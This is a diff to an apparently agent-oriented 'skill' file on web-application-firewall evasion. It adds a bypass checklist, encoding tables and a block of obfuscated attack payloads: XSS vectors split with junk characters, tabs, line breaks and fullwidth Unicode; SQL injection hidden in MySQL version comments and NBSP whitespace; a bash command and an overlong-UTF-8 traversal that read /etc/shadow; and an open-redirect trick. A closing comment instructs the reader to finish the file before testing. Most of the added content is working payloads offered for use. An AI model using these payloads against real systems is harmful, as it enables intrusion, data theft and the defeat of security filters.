@@ -136,8 +136,14 @@ python3 obfu.py -s '<svg/onload=prompt()//' -e ibm037 -ueo
 6. Test comment injection: `un/**/ion`
 7. Test wildcard obfuscation: `/???/??t`
 8. Test alternative charsets: IBM037, UTF-16, UTF-32
-9. Test dynamic generation: `'al'+'er'+'t()'`
+9. Test dynamic generation: `'al'+'er'+'t()'` / `eval('con'+'fi'+'rm()')`
 10. Test uninitialized variables: `$u/bin$u/cat$u`
+11. Test junk-char infix (regex confusion): `+-+-1-+-+`, `!#$%&()*+-_.,:;?@[]^` padding
+12. Test CR/LF (`%0A`) and `&Tab;` entity splits inside attributes/schemes
+13. Test fullwidth Unicode alternatives: `＜` `＝` `︵` `。` (U+FF1C/FF1D/FE35/3002)
+14. Test overlong UTF-8 path dots: `%C0AE%C0AE%C0AF` (2-byte overlong `./`)
+15. Test `%a0` (NBSP) as SQL whitespace and `/*!UNION*/` version comments
+16. Test partial %-encode + comment mixes: `%55nION/**/%53ElecT`
 
 ## Encoding Reference
 
@@ -152,6 +158,48 @@ python3 obfu.py -s '<svg/onload=prompt()//' -e ibm037 -ueo
 | Hex Encoding | `0x61646D696E` | String-based filters |
 | Base64 | `YWRtaW4=` | String-based filters |
 | Character Set | IBM037 | UTF-8 only WAFs |
+| Overlong UTF-8 | `%C0AE%C0AE%C0AF` | Path-normalization filters |
+| Fullwidth Unicode | `＜marquee loop＝1 onfinish＝alert︵1)` | ASCII-signature rules |
+| NBSP Whitespace | `'union%a0select` | Strict SQL-space rules |
+| Junk Infix | `+-+-1-+-+confirm()`, `!#$%&()*+-_.,:;?@[]^` | Regex word-boundary rules |
+
+## Regex-Confusion Family (junk / comments / line-breaks / tabs / fullwidth)
+
+```bash
+# Junk-char infix — break regex word-boundary/adjacency; parsers still tokenize the real payload
+<script>+-+-1-+-+confirm()</script>
+<BODY onload!#$%&()*~+-_.,:;?@[/|\]^`=confirm()>
+# padding words + HTML-entity refs inside the event/URL token
+<a aa aaa aaaa aaaaa aaaaaa aaaaaaa aaaaaaaa aaaaaaaaaa href=j&#97v&#97script&#x3A;&#97lert(1)>ClickMe
+
+# HTML-comment prefix + inline comment splitting (browser + MySQL)
+<!--><script>confirm/**/()/**/</script>
+/?id=1+un/**/ion+sel/**/ect+1,2--
+
+# MySQL version comments — invisible to the DB, opaque to WAFs looking for bare keywords
+index.php?page_id=-1 /*!UNION*/ /*!SELECT*/ 1,2,3
+# partial %-encode + comment mix (%55 = 'U', %53 = 'S')
+index.php?page_id=-1 %55nION/**/%53ElecT 1,2,3,4
+# NBSP (%a0) accepted by MySQL as whitespace
+'union%a0select pass from users#
+
+# CR/LF line breaks inside attribute values — kill multiline regexes
+<iframe src="%0Aj%0Aa%0Av%0Aa%0As%0Ac%0Ar%0Ai%0Ap%0At%0A%3Aconfirm(1)">
+# &Tab; entity chain in the scheme — parser rejoins the token, regex sees separators
+<iframe src=j&Tab;a&Tab;v&Tab;a&Tab;s&Tab;c&Tab;r&Tab;i&Tab;p&Tab;t&Tab;:c&Tab;o&Tab;n&Tab;f&Tab;i&Tab;r&Tab;m&Tab;%28&Tab;%29></iframe>
+
+# Fullwidth Unicode alternatives (＜ U+FF1C, ＝ U+FF1D, ︵ U+FE35, 。 U+3002)
+＜marquee loop＝1 onfinish＝alert︵1)>x
+/?redir=http://google。com        # ideographic full stop — open-redirect allowlists assuming ASCII '.'
+
+# JS string concatenation (dynamic generation)
+<script>eval('con'+'fi'+'rm()')</script>
+<iframe/onload='this["src"]="jav"+"as&Tab;cr"+"ipt:con"+"fir"+"m()"';>
+
+# bash quote-concat path splitting — sibling of the uninitialized-variable technique
+/bi'n'''/c''at' /e'tc'/sh''ad'ow
+# overlong UTF-8 (2-byte) for './': ../../etc/shadow → %C0AE%C0AE%C0AF%C0AE%C0AE%C0AFetc%C0AFshadow
+```
 
 ## Alternative Charset Support
 
@@ -178,6 +226,8 @@ python3 obfu.py -s '%3Cscript%3E' -e utf-16 -udi -ueo
 - Multiple decoding layers create confusion (WAF decodes once, backend decodes again)
 - Charset negotiation differences between WAF and application server
 - Different server stacks support different character encodings
+- Junk chars, HTML-comment splits, and `&Tab;`/`%0A` injection break regex adjacency/word-boundary assumptions while browser/DB parsers still tokenize the real payload
+- Unicode dot/equals alternatives (U+3002 `。`, fullwidth `＝`) pass string-equality allowlists that assume ASCII `.`/`=`
 
 ## Gate 0 Validation
 
@@ -185,5 +235,7 @@ python3 obfu.py -s '%3Cscript%3E' -e utf-16 -udi -ueo
 - [ ] Have I tried URL encoding?
 - [ ] Have I tried double URL encoding?
 - [ ] Have I tried alternative character sets?
+- [ ] Have I tried junk-char / comment-split / line-break regex confusion?
+- [ ] Have I tried fullwidth Unicode and overlong UTF-8 variants?
 - [ ] Have I documented which encoding worked?
 <!-- END-OF-SKILL — If you cannot see this marker, you did NOT read the full file. Continue reading (offset/limit) until you reach it before any testing. -->
